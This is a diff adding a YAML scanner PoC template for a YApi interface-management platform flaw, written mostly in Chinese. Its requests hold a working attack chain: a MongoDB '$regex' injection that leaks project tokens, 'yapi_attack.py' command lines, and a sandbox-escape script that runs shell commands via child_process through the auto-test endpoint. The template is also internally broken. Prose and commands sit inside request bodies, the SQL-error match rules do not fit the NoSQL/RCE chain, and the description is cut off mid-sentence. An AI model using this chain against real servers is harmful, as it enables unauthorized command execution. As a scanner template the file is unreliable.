@@ -1,0 +1,153 @@
+Id:
+VulnIde: 'vuln-Tss-4753'
+Name: 'YApi可视化的接口管理平台SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/api/interface/up'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/107.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Content-Type: application/json
+    PostData: |-
+      {
+      "id": -1,
+      "token": {
+      "$regex": "^f"
+      }
+      }
+      将正则表达式改成 ^f ，再次发送会得到“不存在的接口”的报错信息，说明此token包含f。
+      同理利用相同的注入手法获取到用户ID等必要参数，为后续命令执行准备。
+      python3 yapi_attack.py token -u http://192.168.10.212:40001
+      获取用户ID,默认11
+      python3 yapi_attack.py owner -u http://192.168.10.212:40001 -t f95f3478d03191a571b6
+      沙箱逃逸命令执行
+      自动化测试这个功能的路径是/api/open/run_auto_test ，需要传入两个参数，一个是访问这个接口的token，另一个是我们待测试的项目id，Token通过前面注入获得。利用如下接口获取项目ID。
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/api/project/get?token=37fd3d057b3c802a444f9e32118338c213d7d988b7ab967f4e499b026d901023'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/107.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+    PostData: |-
+      python3 yapi_attack.py project -u http://192.168.10.212:40001 -t f95f3478d03191a571b6 -o 11
+      利用/api/project/up接口用于更新project，其中包含pre_script、after_script。利用该接口构造数据包写入待执行命令。
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/api/project/up?token=37fd3d057b3c802a444f9e32118338c213d7d988b7ab967f4e499b026d901023'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:106.0) Gecko/20100101 Firefox/106.0
+      Accept: application/json, text/plain, */*
+      Content-Type: application/json;charset=utf-8
+      Referer: http://192.168.10.212:40001/project/11/setting
+    PostData: |-
+      {"id":11,
+      "name":"example",
+      "after_script":"const sandbox = this\nconst ObjectConstructor = this.constructor\nconst FunctionConstructor = ObjectConstructor.constructor\nconst myfun = FunctionConstructor('return process')\nconst process = myfun()\ncontext.responseData =process.mainModule.require('child_process').execSync('whoami').toString()"
+      }
+      通过api/open/run_auto_test接口自动化测试完成命令执行的触发。
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/api/open/run_auto_test?token=37fd3d057b3c802a444f9e32118338c213d7d988b7ab967f4e499b026d901023&id=11'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:106.0) Gecko/20100101 Firefox/106.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+    PostData: |-
+      python3 yapi_attack.py rce -u http://192.168.10.212:40001 -o 11 -t f95f3478d03191a571b6 --pid 11 --cid 11 -c whoami
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】YApi可视化的接口管理平台SQL注入漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3EYApi可视化的接口管理平台SQL注入漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/YApi\u53ef\u89c6\u5316\u7684\u63a5\u53e3\u7ba1\u7406\u5e73\u53f0SQL\u6ce8\u5165\u6f0f\u6d1e.docx" title="YApi可视化的接口管理平台SQL注入漏洞.docx"%3EYApi可视化的接口管理平台SQL注入漏洞.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  代码分析
+  鉴权模块MongoDB注入获取token
+  YApi是Node.JS编写的代码，数据库采用MongoDB。开放接口是YApi对外提供的一系列接口，使用Token的方式鉴权，用户可以在自己项目的设置页面看到这个项目的Token。
+  YApi所有的控制器均继承自web/server/controllers/base.js 的BaseController ，鉴权相关的操作在init方法中。这个方法由两部分组成，第一部分是判断请求的path是否在白名单里，如果不在则需要检查权限（使用jwt）：
+  这段代码判断了一下当前请求的是否是访问的开放接口的Path，如果是则从query或body中取到一个token，并对token进行校验，校验成功后则将this.$auth设置为true，说明已鉴权。 
+  parseToken(token)是对Token进行了一个AES-CBC-192解密不管解密是否成功，都会调用this.getProjectIdByToken(token) ，在数据库里查找Token，获得其关联的项目ID。如果没找到项目，则直接报Token无效了；如果找到项目，则进行一系列设置，鉴权成功。
+  不管解密是否成功都会进入this.getProjectIdByToken(token)方法。其中的findId方法存在可控变量导致在MongoDB查询存在注入。
+  沙箱逃逸命令执行
+  YApi后台存在pre-request和pre-response的功能，这个位置也可以填写脚本，两个脚本实际上就是HOOK在测试的开始和结束处。调用自动化测试runAutoTest()时会触发preScript中的sandbox方法，跟进变量被传
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-5625）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105625
+PocType: yaml
+PocNum: 4
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: YApi可视化的接口管理平台SQL注入漏洞
+    Description: |
+      【语料描述】YApi可视化的接口管理平台SQL注入漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3EYApi可视化的接口管理平台SQL注入漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/YApi\u53ef\u89c6\u5316\u7684\u63a5\u53e3\u7ba1\u7406\u5e73\u53f0SQL\u6ce8\u5165\u6f0f\u6d1e.docx" title="YApi可视化的接口管理平台SQL注入漏洞.docx"%3EYApi可视化的接口管理平台SQL注入漏洞.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      代码分析
+      鉴权模块MongoDB注入获取token
+      YApi是Node.JS编写的代码，数据库采用MongoDB。开放接口是YApi对外提供的一系列接口，使用Token的方式鉴权，用户可以在自己项目的设置页面看到这个项目的Token。
+      YApi所有的控制器均继承自web/server/controllers/base.js 的BaseController ，鉴权相关的操作在init方法中。这个方法由两部分组成，第一部分是判断请求的path是否在白名单里，如果不在则需要检查权限（使用jwt）：
+      这段代码判断了一下当前请求的是否是访问的开放接口的Path，如果是则从query或body中取到一个token，并对token进行校验，校验成功后则将this.$auth设置为true，说明已鉴权。 
+      parseToken(token)是对Token进行了一个AES-CBC-192解密不管解密是否成功，都会调用this.getProjectIdByToken(token) ，在数据库里查找Token，获得其关联的项目ID。如果没找到项目，则直接报Token无效了；如果找到项目，则进行一系列设置，鉴权成功。
+      不管解密是否成功都会进入this.getProjectIdByToken(token)方法。其中的findId方法存在可控变量导致在MongoDB查询存在注入。
+      沙箱逃逸命令执行
+      YApi后台存在pre-request和pre-response的功能，这个位置也可以填写脚本，两个脚本实际上就是HOOK在测试的开始和结束处。调用自动化测试runAutoTest()时会触发preScript中的sandbox方法，跟进变量被传
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-5625）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-5625)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-5625). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
